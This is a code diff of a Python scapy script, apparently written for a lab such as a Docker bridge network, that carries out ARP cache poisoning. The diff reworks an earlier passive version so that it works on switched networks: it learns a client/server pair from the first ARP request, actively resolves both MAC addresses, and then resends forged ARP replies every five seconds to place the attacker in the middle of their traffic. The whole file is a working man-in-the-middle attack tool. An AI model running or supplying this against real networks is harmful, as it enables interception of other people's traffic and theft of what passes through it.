@@ -1,69 +1,104 @@
-from scapy import sniff, ARP, Ether, conf, get_if_hwaddr, sendp, AsyncSniffer
+from scapy.all import ARP, Ether, conf, get_if_hwaddr, sendp, srp, AsyncSniffer
+from colorama import Fore, Style, init as colorama_init
 from time import sleep
+
 """
-Works with IPv4 packets
-Assumes that the first request recieved will have a response
-It takes the first ARP request recieved, labels the requester as the client, and the requestee as the server
-It then forges poisoned ARP responses to both the client and server, and sends them every 5 seconds until the script is aborted.
+Works with IPv4 packets.
+
+Bootstrap:
+  It waits for the first ARP *request* on the wire, and from it labels the
+  requester as the client and the requestee as the server.
+
+  It then actively ARP-resolves both IPs itself. On a switched / bridged L2
+  (like a Docker bridge) the victim<->server reply is unicast and never reaches
+  a third party, so we CANNOT passively sniff it. Instead the attacker sends its
+  own ARP requests; the replies come straight back to us because we are the
+  requester, which is how we learn clientMAC and serverMAC on a switch.
+
+  It then forges poisoned ARP replies to both the client and the server and
+  resends them every 5 seconds until the script is aborted, so each side keeps
+  believing the attacker's MAC owns the other's IP.
 """
 
-# Gets the MAC of device running this script. Default is MAC of IPv4 interface, might need to switch depending on interface used.
+colorama_init()
+
+def info(msg):
+    print(f"{Fore.CYAN}[*]{Style.RESET_ALL} {msg}")
+
+def good(msg):
+    print(f"{Fore.GREEN}[+]{Style.RESET_ALL} {msg}")
+
+def warn(msg):
+    print(f"{Fore.YELLOW}[!]{Style.RESET_ALL} {msg}")
+
+# MAC of the interface we attack from. Default is the MAC of the IPv4 interface;
+# may need switching depending on the interface used.
 selfMAC = get_if_hwaddr(conf.iface)
+info(f"Attacking from {conf.iface} ({selfMAC})")
 
-requestARP, responseARP = [], []
+# Learn the client/server pair from the first ARP request we see.
+requestARP = []
 serverIP, clientIP = None, None
 
 def packet_handler(pkt):
-    """
-    Specifies function to be run on every packet sniffed with the AsyncSniffer below.
-    """
-    # If the current packet is not an ARP packet, wait for the next packet
+    """Latch onto the first ARP request we see and read off the two IPs."""
     if ARP not in pkt:
         return
-
-    # If the packet is an ARP request, and we haven't recieved one yet, save it along with its source and dest IPs
+    # We only care about ARP requests (op=1). The first one we see is enough to
+    # label the client and server.
     if pkt[ARP].op == 1 and not requestARP:
         requestARP.append(pkt)
-        global serverIP 
+        global serverIP, clientIP
         serverIP = pkt[ARP].pdst
-        global clientIP 
         clientIP = pkt[ARP].psrc
 
-    # If we've recieved a request alr, and we recieve a response with IP's corresponding with the request, save it.
-    elif requestARP and pkt[ARP].op == 2 and pkt[ARP].psrc == serverIP and pkt[ARP].pdst == clientIP:
-        responseARP.append(pkt)
-
-# Creates a packet sniffer than runs the method above to get a ARP request and response without 
+info("Waiting for the first ARP request to pick a client/server pair...")
 sniffer = AsyncSniffer(filter="arp", prn=packet_handler)
-
-# Ensures the sniffer continues sniffing until both a request and response are captured
 sniffer.start()
-while not responseARP: sleep(1)
+while not requestARP:
+    sleep(1)
 sniffer.stop()
+good(f"client = {clientIP}   server = {serverIP}")
 
+# Resolve both MACs by sending our own ARP requests (on a switch).
+def resolve_mac(ip):
+    """Broadcast an ARP request for ip and return the MAC that answers us."""
+    ans, _ = srp(
+        Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=ip),
+        timeout=2, retry=3, verbose=0,
+    )
+    for _, reply in ans:
+        return reply[ARP].hwsrc
+    return None
 
-# Store the client's (request sender's) MAC addresses
-clientMAC =  requestARP[0][Ether].src
+clientMAC = resolve_mac(clientIP)
+serverMAC = resolve_mac(serverIP)
 
-# Store the server's (request reciever's) MAC address
-serverMAC = responseARP[0][Ether].src
+if not clientMAC or not serverMAC:
+    warn(f"Could not resolve both MACs (client={clientMAC}, server={serverMAC}). Aborting.")
+    raise SystemExit(1)
 
-# Create ARP poisoning reply to the client, just swap out server MAC with our own, while leaving the IP the same.
-client_reply = responseARP[0].copy()
-client_reply[Ether].src = selfMAC
-client_reply[ARP].hwsrc = selfMAC
+good(f"client {clientIP} is at {clientMAC}")
+good(f"server {serverIP} is at {serverMAC}")
 
-# Create ARP poisoning reply to the server, keep the MAC as our own, but swap the IP addresses, and set dest MAC to the server
-server_reply = client_reply.copy()
+# Build the two ARP replies we will send to poison both sides.
+# To the client: "serverIP is at <our MAC>"  -> client sends server-bound traffic to us.
+client_reply = Ether(dst=clientMAC) / ARP(
+    op=2, psrc=serverIP, hwsrc=selfMAC, pdst=clientIP, hwdst=clientMAC,
+)
+# To the server: "clientIP is at <our MAC>"  -> server sends client-bound traffic to us.
+server_reply = Ether(dst=serverMAC) / ARP(
+    op=2, psrc=clientIP, hwsrc=selfMAC, pdst=serverIP, hwdst=serverMAC,
+)
 
-server_reply[Ether].dst = serverMAC
-server_reply[ARP].hwdst = serverMAC
-
-server_reply[ARP].psrc = clientIP
-server_reply[ARP].pdst = serverIP
-
-# Continue poisoning the client and server every 5 seconds until the script is aborted
-while True: 
-    sleep(5)
-    sendp(client_reply)
-    sendp(server_reply)
+# Keep sending the two replies every 5 seconds until the user aborts.
+info("Poisoning both sides every 5s. Ctrl+C to stop.")
+try:
+    while True:
+        sendp(client_reply, verbose=0)
+        sendp(server_reply, verbose=0)
+        good(f"sent: {serverIP} is-at {selfMAC} -> {clientIP} | "
+             f"{clientIP} is-at {selfMAC} -> {serverIP}")
+        sleep(5)
+except KeyboardInterrupt:
+    warn("Stopped. (ARP caches will recover on their own once poisoning stops.)")
